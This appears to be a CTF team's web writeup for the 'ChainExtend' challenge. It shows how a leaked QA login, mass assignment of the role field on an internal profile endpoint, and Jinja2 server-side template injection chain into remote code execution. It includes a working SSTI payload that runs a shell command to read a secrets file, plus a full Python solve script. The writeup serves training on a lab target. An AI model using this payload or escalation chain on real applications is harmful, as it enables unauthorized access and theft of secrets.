@@ -1,0 +1,261 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>ChainExtend · RedReaper Qualification 2026 writeup · NXT_CTFS</title>
+<meta name="description" content="A public staging page leaks a QA login; a leftover internal profile endpoint lets a plain user grant itself admin via mass assignment, unlocking an admin audit report that renders Jinja2 server-side for RCE." />
+<link rel="icon" href="../images/brand/logo-v2.png" type="image/png" />
+<link rel="stylesheet" href="../css/fonts.css?v=80d02232" />
+<link rel="stylesheet" href="../css/base.css?v=158fffd0" />
+<link rel="stylesheet" href="../css/components.css?v=2f973cf7" />
+<link rel="stylesheet" href="../css/pages.css?v=15906e9c" />
+<script>document.documentElement.classList.add('js');</script>
+</head>
+<body>
+
+<nav class="nav" id="nav">
+  <div class="container nav-inner">
+    <div class="nav-id">
+      <a href="../index.html#top" class="brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span class="brand-name">NXT_CTFS</span>
+      </a>
+    </div>
+    <div class="nav-links">
+      <a href="../writeups.html" class="is-active">writeups</a>
+      <a href="../index.html#team">team</a>
+      <a href="../index.html#shell">try a box</a>
+      <a href="../index.html#join">join</a>
+    </div>
+    <div class="nav-cta">
+      <a href="../index.html#join" class="btn btn-secondary">Join us</a>
+      <button class="nav-toggle" id="navToggle" aria-label="Toggle menu" aria-expanded="false">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <line x1="4" y1="7" x2="20" y2="7"></line>
+          <line x1="4" y1="12" x2="20" y2="12"></line>
+          <line x1="4" y1="17" x2="20" y2="17"></line>
+        </svg>
+      </button>
+    </div>
+  </div>
+  <div class="mobile-panel" id="mobilePanel">
+    <a href="../writeups.html">writeups</a>
+    <a href="../index.html#team">team</a>
+    <a href="../index.html#shell">try a box</a>
+    <a href="../index.html#join">join</a>
+  </div>
+</nav>
+
+<div class="wu-progress" aria-hidden="true"><div class="wu-progress-bar" id="wuProgress"></div></div>
+  <main class="page-main container" id="top">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../index.html#top">nxt_ctfs</a> <span aria-hidden="true">/</span> <a href="../writeups.html">writeups</a> <span aria-hidden="true">/</span> <a href="../events/redreaper-qualification-2026.html">redreaper-qualification-2026</a> <span aria-hidden="true">/</span> <span>chainextend</span></nav>
+
+  <header class="page-head">
+    
+    <div class="page-head-body">
+      <h1>ChainExtend <span class="page-sub">leaked QA creds to mass-assignment to SSTI</span></h1>
+      <div class="page-meta"><span class="wu-cat wu-cat-web">web</span></div>
+      
+      <div class="wu-flagrow">
+        <span class="wu-flagrow-k">flag</span>
+        <code id="wuFlag">RxR{c1360a7f-a4d3-45e9-aa7d-20dae0db1f2a}</code>
+        <button type="button" class="wu-copy" data-copy="#wuFlag" aria-label="Copy flag">copy</button>
+      </div>
+    </div>
+  </header>
+
+    <div class="wu-layout">
+    <article class="wu-article">
+<p>A document-vault app behind a login. The staging notes are public, the QA account in them works,
+a leftover internal endpoint lets a plain user crown itself admin, and the admin-only audit
+feature renders a Jinja2 template server-side. That last part is a straight line from SSTI to RCE.</p>
+
+<div class="wu-steps">
+      
+      <div class="wu-steps-nav" role="tablist" aria-label="Steps"><button type="button" class="wu-step-dot" role="tab" aria-selected="true" data-step="0">1</button><button type="button" class="wu-step-dot" role="tab" aria-selected="false" data-step="1">2</button><button type="button" class="wu-step-dot" role="tab" aria-selected="false" data-step="2">3</button><button type="button" class="wu-step-dot" role="tab" aria-selected="false" data-step="3">4</button><button type="button" class="wu-step-dot" role="tab" aria-selected="false" data-step="4">5</button></div>
+      <div class="wu-steps-body"><section class="wu-step is-current" data-step="0">
+          <h4 class="wu-step-title"><span class="wu-step-num">1/5</span>Find the exposed staging docs</h4>
+          <p>The brief mentions staging documentation left out during an evacuation. The SPA loads
+<code>/js/app.js</code> / <code>/js/config.js</code> and links a <code>/dev-portal/</code> page - &quot;ChainExtend QA Staging and Crypt
+Notes&quot; - which hands over a sandbox login and names a service:</p>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-text">PATCH /api/internal/users/{id}/profile</code></pre>
+      
+    </figure><p>The email on the page is Cloudflare-obfuscated in a <code>data-cfemail</code> attribute; XOR-decoding it
+with its own first byte gives:</p>
+<figure class="wu-code wu-code-output" data-lines="4">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-text">Email:              alice@vaultsync.io
+Default Password:   Password123!
+Primary Workspace:  Acme Corp (ws-acme-001)
+Role:               user</code></pre>
+      
+    </figure>
+        </section><section class="wu-step" data-step="1">
+          <h4 class="wu-step-title"><span class="wu-step-num">2/5</span>Log in and read the token</h4>
+          <p><code>POST /api/auth/login</code> returns an RS256 JWT (<code>sub</code>/<code>email</code>/<code>role</code>/<code>workspace_id</code>/<code>aud</code>/<code>iss</code>). The
+hint about a &quot;compromised cryptographic gatekeeper&quot; had me reread this twice, but RS256 needs the
+private key to forge, and I had none - so the token wasn&#39;t the way in. Back to the endpoint the
+staging page had already advertised.</p>
+
+        </section><section class="wu-step" data-step="2">
+          <h4 class="wu-step-title"><span class="wu-step-num">3/5</span>Escalate with mass assignment</h4>
+          <p>The leaked endpoint is authenticated but has <strong>no role check</strong>, and accepts the whole profile
+object, <code>role</code> included:</p>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">http</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-http">PATCH /api/internal/users/&lt;my-id&gt;/profile
+{&quot;name&quot;:&quot;Alice&quot;,&quot;email&quot;:&quot;alice@vaultsync.io&quot;,&quot;role&quot;:&quot;admin&quot;}</code></pre>
+      
+    </figure><p>It returns the record with <code>role: admin</code> and the change sticks. A fresh login mints a token that
+already claims admin - mass assignment on a route the frontend&#39;s own TODO said to remove before
+production.</p>
+
+        </section><section class="wu-step" data-step="3">
+          <h4 class="wu-step-title"><span class="wu-step-num">4/5</span>Reach the audit runner</h4>
+          <p><code>/api/audit/report</code> is role-gated to admin/auditor, which is why the escalation mattered. The body
+is camelCase - <code>{&quot;documentId&quot;,&quot;template&quot;,&quot;format&quot;}</code> - and a snake_case body gives a 400 that reads
+like the fields are missing entirely rather than just misspelled.</p>
+
+        </section><section class="wu-step" data-step="4">
+          <h4 class="wu-step-title"><span class="wu-step-num">5/5</span>SSTI to RCE</h4>
+          <p><code>template</code> is rendered as Jinja2 server-side. <code>{{ 7*7 }}</code> -&gt; <code>49</code> confirms it; from there:</p>
+<figure class="wu-code" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">{{ lipsum.__globals__.os.popen(<span class="hljs-string">&#x27;cat /run/secrets/flag&#x27;</span>).read() }}</span></span></code></pre>
+      
+    </figure><p><code>entrypoint.sh</code> writes the platform&#39;s <code>$FLAG</code> into <code>/run/secrets/flag</code> at boot, so that&#39;s where the
+flag lives.</p>
+
+        </section></div>
+      <div class="wu-steps-controls">
+        <button type="button" class="wu-step-prev">&larr; prev</button>
+        <button type="button" class="wu-step-showall">show all</button>
+        <button type="button" class="wu-step-next">next &rarr;</button>
+      </div>
+    </div>
+
+<div class="wu-admon wu-admon-pitfall">
+      <p class="wu-admon-h">Pitfall</p>
+      <p>Sending the escalation PATCH without an <code>Authorization</code> header first gives a 401, which briefly
+looks like a role wall. It isn&#39;t - the endpoint just needs <em>any</em> valid session, admin or not.</p>
+
+    </div>
+
+<details class="wu-spoiler">
+      <summary>Show the full solve script</summary>
+      <div class="wu-spoiler-body"><figure class="wu-code is-collapsible" data-lines="28">
+      <figcaption>
+        <span class="wu-code-title">solve.py</span>
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-5" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-5"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-keyword">import</span> requests</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">BASE = <span class="hljs-string">&quot;https://&lt;instance&gt;.redx.site&quot;</span></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">CREDS = {<span class="hljs-string">&quot;email&quot;</span>: <span class="hljs-string">&quot;alice@vaultsync.io&quot;</span>, <span class="hljs-string">&quot;password&quot;</span>: <span class="hljs-string">&quot;Password123!&quot;</span>}</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">DOC = <span class="hljs-string">&quot;&lt;any document id from GET /api/documents&gt;&quot;</span></span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc">s = requests.Session()</span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">login</span>():</span></span>
+<span class="wu-line" data-line="10"><span class="wu-ln">10</span><span class="wu-lc">    j = s.post(BASE + <span class="hljs-string">&quot;/api/auth/login&quot;</span>, json=CREDS).json()</span></span>
+<span class="wu-line" data-line="11"><span class="wu-ln">11</span><span class="wu-lc">    s.headers[<span class="hljs-string">&quot;Authorization&quot;</span>] = <span class="hljs-string">&quot;Bearer &quot;</span> + j[<span class="hljs-string">&quot;token&quot;</span>]</span></span>
+<span class="wu-line" data-line="12"><span class="wu-ln">12</span><span class="wu-lc">    <span class="hljs-keyword">return</span> j[<span class="hljs-string">&quot;user&quot;</span>][<span class="hljs-string">&quot;id&quot;</span>]</span></span>
+<span class="wu-line" data-line="13"><span class="wu-ln">13</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="14"><span class="wu-ln">14</span><span class="wu-lc">uid = login()</span></span>
+<span class="wu-line" data-line="15"><span class="wu-ln">15</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="16"><span class="wu-ln">16</span><span class="wu-lc"><span class="hljs-comment"># leftover internal route: auth&#x27;d, but no role check and role is mass-assignable</span></span></span>
+<span class="wu-line" data-line="17"><span class="wu-ln">17</span><span class="wu-lc">s.patch(<span class="hljs-string">f&quot;<span class="hljs-subst">{BASE}</span>/api/internal/users/<span class="hljs-subst">{uid}</span>/profile&quot;</span>,</span></span>
+<span class="wu-line" data-line="18"><span class="wu-ln">18</span><span class="wu-lc">        json={<span class="hljs-string">&quot;name&quot;</span>: <span class="hljs-string">&quot;Alice&quot;</span>, <span class="hljs-string">&quot;email&quot;</span>: CREDS[<span class="hljs-string">&quot;email&quot;</span>], <span class="hljs-string">&quot;role&quot;</span>: <span class="hljs-string">&quot;admin&quot;</span>})</span></span>
+<span class="wu-line" data-line="19"><span class="wu-ln">19</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="20"><span class="wu-ln">20</span><span class="wu-lc">login()  <span class="hljs-comment"># new JWT now carries role=admin</span></span></span>
+<span class="wu-line" data-line="21"><span class="wu-ln">21</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="22"><span class="wu-ln">22</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">render</span>(<span class="hljs-params">tmpl</span>):</span></span>
+<span class="wu-line" data-line="23"><span class="wu-ln">23</span><span class="wu-lc">    r = s.post(BASE + <span class="hljs-string">&quot;/api/audit/report&quot;</span>,</span></span>
+<span class="wu-line" data-line="24"><span class="wu-ln">24</span><span class="wu-lc">               json={<span class="hljs-string">&quot;documentId&quot;</span>: DOC, <span class="hljs-string">&quot;template&quot;</span>: tmpl, <span class="hljs-string">&quot;format&quot;</span>: <span class="hljs-string">&quot;text&quot;</span>})</span></span>
+<span class="wu-line" data-line="25"><span class="wu-ln">25</span><span class="wu-lc">    <span class="hljs-keyword">return</span> r.json()[<span class="hljs-string">&quot;rendered&quot;</span>]</span></span>
+<span class="wu-line" data-line="26"><span class="wu-ln">26</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="27"><span class="wu-ln">27</span><span class="wu-lc"><span class="hljs-built_in">print</span>(render(<span class="hljs-string">&quot;{{ 7*7 }}&quot;</span>))                                       <span class="hljs-comment"># 49</span></span></span>
+<span class="wu-line" data-line="28"><span class="wu-ln">28</span><span class="wu-lc"><span class="hljs-built_in">print</span>(render(<span class="hljs-string">&quot;{{ lipsum.__globals__.os.popen(&#x27;cat /run/secrets/flag&#x27;).read() }}&quot;</span>))</span></span></code></pre>
+      <button type="button" class="wu-code-more" aria-expanded="false" data-more="+16 lines" data-less="show less">+16 lines</button>
+    </figure></div>
+    </details>
+
+<div class="wu-admon wu-admon-note">
+      <p class="wu-admon-h">Note</p>
+      <p>Once RCE landed, a listing showed the RS256 signing keys sitting readable in <code>/app/keys</code> - by
+then unnecessary, since the audit template already had the flag. The page also carries a
+<code>Verified flag: RxR{R4lly_i_g0t_187_kdn4h}</code> banner string; the challenge id baked right into it is
+the tell that it&#39;s planted bait, not the flag.</p>
+
+    </div>
+<h2 id="flag"><a class="wu-anchor" href="#flag" aria-hidden="true">#</a>Flag</h2>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-6" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-6"><code class="language-text">RxR{c1360a7f-a4d3-45e9-aa7d-20dae0db1f2a}</code></pre>
+      
+    </figure><p>The flag belongs to the container it&#39;s read on - <code>$FLAG</code> regenerates per instance, so this is the
+value the instance I held returned.</p>
+
+    </article>
+    <nav class="wu-toc" aria-label="On this page">
+        <button type="button" class="wu-toc-toggle" aria-expanded="false">On this page</button>
+        <p class="wu-toc-h">On this page</p>
+        <ol><li><a href="#flag">Flag</a></li></ol>
+      </nav>
+  </div>
+
+  <nav class="wu-pager" aria-label="More writeups">
+    <a class="wu-pager-link wu-pager-prev" href="the-star-outside-the-crop.html"><span class="wu-pager-dir">&larr; Previous</span><span class="wu-pager-name">the star outside the crop</span></a>
+    <a class="wu-pager-link wu-pager-next" href="the-forgotten-return.html"><span class="wu-pager-dir">Next &rarr;</span><span class="wu-pager-name">The Forgotten Return</span></a>
+  </nav>
+</main>
+
+<footer class="footer container">
+  <div class="footer-grid">
+    <div>
+      <a href="../index.html#top" class="footer-brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span>NXT_CTFS</span>
+      </a>
+      <p class="footer-tag">A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="footer-col">
+      <h4>Connect</h4>
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+  </div>
+  <div class="footer-bottom">
+    <span>&copy; 2026 NXT_CTFS. All rights reserved.</span>
+    <span class="footer-hint">Two flags on this page. One is in the sandbox.</span>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=f4895203"></script>
+</body>
+</html>
